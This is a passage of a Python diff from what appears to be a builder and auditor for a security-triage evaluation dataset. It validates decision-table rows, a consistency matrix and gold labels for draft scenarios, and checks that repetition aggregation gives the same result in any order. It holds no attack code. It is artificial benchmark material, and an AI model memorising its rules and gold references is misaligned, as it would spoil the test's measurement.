+        exp_c = {"benign": {"none_observed"}, "insufficient_evidence": {"undetermined"}, "conflicting": {"undetermined"}}.get(v)
+        if exp_c and c not in exp_c:
+            problems.append(f"row {rid}: compromise {c} with verdict {v}")
+        if v == "benign" and t != "low":
+            problems.append(f"row {rid}: benign with triage {t}")
+        if c in {"probable", "confirmed"} and t != "critical":
+            problems.append(f"row {rid}: compromise {c} but triage {t}")
+        if v in {"malicious", "conflicting"} and t not in {"high", "critical"} and not (v == "malicious" and c == "attempted" and "P1-only" in path):
+            problems.append(f"row {rid}: D-17 violated ({v}, {c}, {t}, path {path})")
+        if re.search(r"\bS[12]\b", path) and v != "benign" and t != "critical":
+            problems.append(f"row {rid}: an unexplained S must be critical")
+        if v == "malicious" and re.fullmatch(r"S2", path.strip()) and c != "undetermined":
+            problems.append(f"row {rid}: S2 contact alone must give compromise undetermined (R-6)")
+        if re.search(r"\bSP\b", path) and "alone" in path and v != "insufficient_evidence":
+            problems.append(f"row {rid}: a suspicious pattern alone must not establish M")
+    matrix = md_table(text, "### 5.12")
+    used = set()
+    for r in matrix:
+        if len(r) != 4:
+            problems.append(f"matrix row with {len(r)} cells: {r[:2]}"); continue
+        rule, _stmt, case, expected = r
+        want = tuple(x.strip() for x in expected.split("/"))
+        if case.startswith("T:"):
+            rid = case[2:]
+            used.add(rid)
+            if rid not in table:
+                problems.append(f"matrix {rule}: unknown decision-table row {rid}"); continue
+            got = table[rid][:3]
+        elif re.fullmatch(r"D[1-5]", case):
+            g = S[int(case[1]) - 1]["gold"]
+            got = (g["verdict"], g["compromise_assessment"], g["triage_priority"])
+        else:
+            problems.append(f"matrix {rule}: unparsable case {case}"); continue
+        if got != want:
+            problems.append(f"matrix {rule} {case}: expected {want}, document/draft gives {got}")
+    for rid in table:
+        if rid not in used:
+            notes.append(f"decision-table row {rid} is not referenced by the consistency matrix")
+    drafts_in_matrix = {r[2] for r in matrix if len(r) == 4 and re.fullmatch(r"D[1-5]", r[2])}
+    for i in range(1, 6):
+        if f"D{i}" not in drafts_in_matrix:
+            problems.append(f"draft D{i} has no consistency-matrix row")
+    # repetition aggregation spec (section 9): majority / unstable and median must be deterministic and order-free
+    import itertools
+
+    def majority(xs):
+        best = [v for v in set(xs) if xs.count(v) >= 2]
+        return best[0] if best else "unstable"
+    for trip in itertools.product(sorted(VERDICTS), repeat=3):
+        outs = {majority(list(p)) for p in itertools.permutations(trip)}
+        if len(outs) != 1:
+            problems.append(f"majority not permutation-invariant for {trip}")
+    for trip in itertools.product(TRIAGE_ORDER, repeat=3):
+        outs = {sorted(p, key=TRIAGE_ORDER.index)[1] for p in itertools.permutations(trip)}
+        if len(outs) != 1:
+            problems.append(f"median triage not permutation-invariant for {trip}")
+    print(f"decision-table rows: {len(table)}; consistency-matrix rows: {len(matrix)}; drafts covered: {sorted(drafts_in_matrix)}")
+    for n in notes:
+        print("NOTE:", n)
+    for p in problems:
+        print("PROBLEM:", p)
+    if problems:
+        raise SystemExit(f"AUDIT FAILED: {len(problems)} problem(s)")
+    print("AUDIT OK: no superseded versions; decision table satisfies the COMP/TRIAGE invariants; matrix agrees with the table "
+          "and with the v4 drafts; repetition aggregation is permutation-invariant over all 64 verdict and 64 triage triples")
+
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--check", action="store_true")
+    ap.add_argument("--force", action="store_true")
+    ap.add_argument("--selftest", action="store_true")
+    ap.add_argument("--audit-doc", action="store_true")
+    a = ap.parse_args()
+    check_prior_versions()
+    new = TEXT.encode("utf-8")
+    if a.selftest:
+        selftest()
+        return
+    if a.audit_doc:
+        audit_doc()
+        return
+    if a.check:
+        old = OUT.read_bytes() if OUT.exists() else None
+        if old != new:
+            raise SystemExit(f"CHECK FAILED: {OUT.name} differs from a fresh build (content was altered or the builder changed)")
+        print("CHECK OK", OUT.name, "sha256:", hashlib.sha256(new).hexdigest()[:16], "| prior versions unchanged:", ", ".join(PRIOR))
+        return
+    write_guarded(OUT, new, a.force)
+    assert json.loads(OUT.read_text(encoding="utf-8")) == json.loads(TEXT)
+    print(OUT, "sha256:", hashlib.sha256(new).hexdigest()[:16], "scenarios:", len(S),
+          "events:", sum(len(s["events"]) for s in S), "telemetry groups:", sum(len(s["telemetry_groups"]) for s in S),
+          "context records:", sum(len(s["context_records"]) for s in S))
+
+
+if __name__ == "__main__":
+    main()
